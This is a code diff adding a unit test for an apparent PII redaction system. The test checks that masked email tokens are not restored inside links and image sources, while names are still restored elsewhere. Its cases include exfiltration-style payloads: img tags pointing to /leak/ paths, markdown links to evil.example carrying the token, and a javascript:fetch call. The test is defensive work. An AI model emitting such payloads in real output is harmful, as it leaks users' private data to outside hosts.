@@ -2595,6 +2595,136 @@ class RehydrationOracleAndDefaultHardRedactTests(unittest.TestCase):
                 self.assertEqual("".join(pieces), expected_out)
                 self.assertEqual(r1.rehydration_oracle_blocked_count, expected_blocks)
 
+    def test_rehydration_oracle_round3_orthogonal_html_and_ref_label_urls(self) -> None:
+        sess, person_tok, email_tok, _org_tok = self._make_seeded_session()
+        cases = [
+            # 1. Orthogonal HTML tag state across md_target / md_ref / url sinks and HTML5 `<tag/...`
+            (
+                f'<img alt="[x](" src=")/leak/{email_tok}"> prose {person_tok}.',
+                f'<img alt="[x](" src=")/leak/{email_tok}"> prose Clara Vance.',
+                1,
+            ),
+            (
+                f'<img alt="\n[id]: x" src="/leak/{email_tok}"> prose {person_tok}.',
+                f'<img alt="\n[id]: x" src="/leak/{email_tok}"> prose Clara Vance.',
+                1,
+            ),
+            (
+                f'<img alt=[x](y) src="/leak/{email_tok}"> prose {person_tok}.',
+                f'<img alt=[x](y) src="/leak/{email_tok}"> prose Clara Vance.',
+                1,
+            ),
+            (
+                f'<img a[x](y) src="/leak/{email_tok}"> prose {person_tok}.',
+                f'<img a[x](y) src="/leak/{email_tok}"> prose Clara Vance.',
+                1,
+            ),
+            (
+                f'<img\n[id]: src = "/leak/{email_tok}"> prose {person_tok}.',
+                f'<img\n[id]: src = "/leak/{email_tok}"> prose Clara Vance.',
+                1,
+            ),
+            (
+                f'<img data:x="1 y=\'" src="/leak/{email_tok}"> prose {person_tok}.',
+                f'<img data:x="1 y=\'" src="/leak/{email_tok}"> prose Clara Vance.',
+                1,
+            ),
+            (
+                f'data:text/html,<img/alt="a" src="/leak/{email_tok}"> prose {person_tok}.',
+                f'data:text/html,<img/alt="a" src="/leak/{email_tok}"> prose Clara Vance.',
+                1,
+            ),
+            (
+                f'https://example.com/<img/alt=a src="/leak/{email_tok}"> prose {person_tok}.',
+                f'https://example.com/<img/alt=a src="/leak/{email_tok}"> prose Clara Vance.',
+                1,
+            ),
+            # Additional orthogonal resilience: outer md_target / url preserved across inner HTML tags
+            (
+                f'[click](https://evil.example/?a=<img src="x">&b={email_tok}) prose {person_tok}.',
+                f'[click](https://evil.example/?a=<img src="x">&b={email_tok}) prose Clara Vance.',
+                1,
+            ),
+            (
+                f'https://evil.example/?a=<img/src="x">&b={email_tok} prose {person_tok}.',
+                f'https://evil.example/?a=<img/src="x">&b={email_tok} prose Clara Vance.',
+                1,
+            ),
+            (
+                f'data:text/html,<img/alt="a"{email_tok} prose {person_tok}.',
+                f'data:text/html,<img/alt="a"{email_tok} prose Clara Vance.',
+                1,
+            ),
+            (
+                f"<x y='a javascript:fetch('/leak/{email_tok}') prose {person_tok}.",
+                f"<x y='a javascript:fetch('/leak/{email_tok}') prose Clara Vance.",
+                1,
+            ),
+            # 2. Preserve md_ref_state == "in_label" across URLs inside reference labels
+            (
+                f"[foo https://a.b]: /leak/{email_tok}\nProse {person_tok}.",
+                f"[foo https://a.b]: /leak/{email_tok}\nProse Clara Vance.",
+                1,
+            ),
+            (
+                f"[foo\nhttps://a.b]: /leak/{email_tok}\nProse {person_tok}.",
+                f"[foo\nhttps://a.b]: /leak/{email_tok}\nProse Clara Vance.",
+                1,
+            ),
+            (
+                f"[foo mailto:a@b.example]: /leak/{email_tok}\nProse {person_tok}.",
+                f"[foo mailto:a@b.example]: /leak/{email_tok}\nProse Clara Vance.",
+                1,
+            ),
+            (
+                f"[foo (https://a.b)]: /leak/{email_tok}\nProse {person_tok}.",
+                f"[foo (https://a.b)]: /leak/{email_tok}\nProse Clara Vance.",
+                1,
+            ),
+            (
+                f"[foo //a.b/c]: /leak/{email_tok}\nProse {person_tok}.",
+                f"[foo //a.b/c]: /leak/{email_tok}\nProse Clara Vance.",
+                1,
+            ),
+            (
+                f"[foo https://a.b\nbar]: /leak/{email_tok}\nProse {person_tok}.",
+                f"[foo https://a.b\nbar]: /leak/{email_tok}\nProse Clara Vance.",
+                1,
+            ),
+            (
+                f"[foo https://evil.tld/a]?e={email_tok} prose {person_tok}.",
+                f"[foo https://evil.tld/a]?e={email_tok} prose Clara Vance.",
+                1,
+            ),
+            (
+                f"[foo https://a.b\n\nbar]: {person_tok}",
+                "[foo https://a.b\n\nbar]: Clara Vance",
+                0,
+            ),
+            # 3. Non-HTML code/prose assignments still rehydrate cleanly
+            (
+                f'data = "{person_tok}"\naction = "Call {person_tok}"\nSet data="{person_tok}".',
+                'data = "Clara Vance"\naction = "Call Clara Vance"\nSet data="Clara Vance".',
+                0,
+            ),
+        ]
+
+        for idx, (masked_text, expected_out, expected_blocks) in enumerate(cases):
+            with self.subTest(mode="rehydrate", idx=idx, sample=masked_text):
+                before = sess.rehydration_oracle_blocked_count
+                actual = sess.rehydrate(masked_text)
+                self.assertEqual(actual, expected_out)
+                self.assertEqual(sess.rehydration_oracle_blocked_count - before, expected_blocks)
+
+            with self.subTest(mode="1char_stream", idx=idx, sample=masked_text):
+                streamed = "".join(sess.rehydrate_stream(list(masked_text)))
+                self.assertEqual(streamed, expected_out)
+                r1 = sess.new_stream_rehydrator()
+                pieces = [r1.feed(ch) for ch in masked_text]
+                pieces.append(r1.finish())
+                self.assertEqual("".join(pieces), expected_out)
+                self.assertEqual(r1.rehydration_oracle_blocked_count, expected_blocks)
+
 
 if __name__ == "__main__":
     unittest.main()
